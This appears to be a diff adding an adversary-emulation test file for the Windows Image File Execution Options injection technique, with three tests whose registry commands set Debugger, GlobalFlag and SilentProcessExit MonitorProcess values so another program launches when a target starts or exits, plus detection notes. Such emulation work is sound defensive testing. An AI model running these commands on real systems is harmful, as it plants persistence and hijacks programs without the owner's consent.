@@ -1,0 +1,189 @@
+attack_technique: T1546.012
+display_name: 'Event Triggered Execution: Image File Execution Options Injection'
+tactics:
+  - persistence
+  - privilege-escalation
+description: Adversaries use Image File Execution Options (Debugger, GlobalFlag with SilentProcessExit) so their
+  program starts whenever a chosen program starts or exits.
+defenses:
+  - Monitoring the IFEO and SilentProcessExit keys.
+  - Restricting administrator rights; these keys are under HKLM.
+tests:
+  - id: 13880dc9-827b-4444-b5af-138cfd519463
+    name: Silent process exit monitor set for notepad.exe
+    description: Sets GlobalFlag 512 (FLG_MONITOR_SILENT_PROCESS_EXIT) for notepad.exe and a SilentProcessExit MonitorProcess
+      of cmd.exe, so cmd.exe starts whenever Notepad exits.
+    source:
+      type: art
+      art_guid: 46b1f278-c8ee-4aa5-acce-65e77b11f3c1
+      art_name: IFEO Global Flags
+      changes: The runner saves all three values and restores them, removing keys it created; success checks the values
+        read back.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      target_binary:
+        description: Program to monitor.
+        type: string
+        default: notepad.exe
+      payload_binary:
+        description: Program to start when it exits.
+        type: path
+        default: C:\Windows\System32\cmd.exe
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\#{target_binary}
+        value: GlobalFlag
+      - key: HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\#{target_binary}
+        value: ReportingMode
+      - key: HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\#{target_binary}
+        value: MonitorProcess
+    execute:
+      shell: cmd
+      command: |
+        REG ADD "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\#{target_binary}" /v GlobalFlag /t REG_DWORD /d 512 /f || exit /b 1
+        REG ADD "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\#{target_binary}" /v ReportingMode /t REG_DWORD /d 1 /f || exit /b 1
+        REG ADD "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\#{target_binary}" /v MonitorProcess /d "#{payload_binary}" /f || exit /b 1
+        reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\#{target_binary}" /v MonitorProcess >nul || exit /b 1
+        exit /b 0
+    success_criteria: GlobalFlag, ReportingMode and MonitorProcess are set.
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: Debugger values under Image File Execution Options, GlobalFlag 0x200 with SilentProcessExit ReportingMode
+        and MonitorProcess, and WerFault.exe starting the MonitorProcess program when the target exits.
+      false_positives: Developers set Debugger values for debugging; MonitorProcess pointing at shells is not legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1546/012/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.012/T1546.012.yaml
+
+  - id: baa8f095-519f-45de-af19-e27ff996de38
+    name: Silent process exit monitor that starts the calculator when whoami.exe exits
+    description: Sets GlobalFlag 512 and a SilentProcessExit MonitorProcess for whoami.exe, then runs whoami.exe;
+      when it exits, WerFault.exe starts the monitor command, which opens the calculator.
+    source:
+      type: art
+      art_guid: 13117939-c9b2-4a43-999e-0a543df92f0d
+      art_name: GlobalFlags in Image File Execution Options
+      changes: Creates the keys only if missing (ART's New-Item -Force replaces an existing key and its values); the
+        runner saves the three values and restores them; success checks the calculator started; cleanup stops only
+        calculators the test started.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      process:
+        description: Program to monitor.
+        type: string
+        default: whoami.exe
+      cmd_to_run:
+        description: Command to run when it exits.
+        type: string
+        default: cmd.exe /c calc.exe
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\#{process}
+        value: GlobalFlag
+      - key: HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\#{process}
+        value: ReportingMode
+      - key: HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\#{process}
+        value: MonitorProcess
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1546.012-calc.txt"
+        $ifeo = "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\#{process}"
+        $spe = "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\#{process}"
+        foreach ($k in $ifeo, $spe) { if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null } }
+        New-ItemProperty -Path $ifeo -Name GlobalFlag -Value 512 -PropertyType DWord -Force | Out-Null
+        New-ItemProperty -Path $spe -Name ReportingMode -Value 1 -PropertyType DWord -Force | Out-Null
+        New-ItemProperty -Path $spe -Name MonitorProcess -Value "#{cmd_to_run}" -PropertyType String -Force | Out-Null
+        Start-Process whoami.exe -WindowStyle Hidden -Wait
+        $n = 0
+        for ($i = 0; $i -lt 15; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1546.012-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "the monitor process did not start a calculator"; exit 1 }
+        exit 0
+    success_criteria: A calculator starts within 15 seconds after whoami.exe exits.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1546.012-calc.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1546.012-calc.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1546.012-calc.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1546.012-calc.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Debugger values under Image File Execution Options, GlobalFlag 0x200 with SilentProcessExit ReportingMode
+        and MonitorProcess, and WerFault.exe starting the MonitorProcess program when the target exits.
+      false_positives: Developers set Debugger values for debugging; MonitorProcess pointing at shells is not legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1546/012/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.012/T1546.012.yaml
+
+  - id: c896d5d3-753e-429d-8117-758dee52b26f
+    name: Debugger value set for calc.exe under Image File Execution Options
+    description: Sets the Debugger value for calc.exe under Image File Execution Options to cmd.exe, so starting the
+      calculator starts cmd.exe instead.
+    source:
+      type: art
+      art_guid: fdda2626-5234-4c90-b163-60849a24c0b8
+      art_name: IFEO Add Debugger
+      changes: The runner saves the value and restores it, removing the key if it created it (ART deletes the value
+        even if one existed); success checks the value reads back.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      target_binary:
+        description: Program to hijack.
+        type: string
+        default: calc.exe
+      payload_binary:
+        description: Program to start instead.
+        type: path
+        default: C:\Windows\System32\cmd.exe
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\#{target_binary}
+        value: Debugger
+    execute:
+      shell: cmd
+      command: |
+        REG ADD "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\#{target_binary}" /v Debugger /d "#{payload_binary}" /f || exit /b 1
+        reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\#{target_binary}" /v Debugger | findstr /i /c:"#{payload_binary}" >nul || exit /b 1
+        exit /b 0
+    success_criteria: The Debugger value points at the payload.
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: Debugger values under Image File Execution Options, GlobalFlag 0x200 with SilentProcessExit ReportingMode
+        and MonitorProcess, and WerFault.exe starting the MonitorProcess program when the target exits.
+      false_positives: Developers set Debugger values for debugging; MonitorProcess pointing at shells is not legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1546/012/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.012/T1546.012.yaml
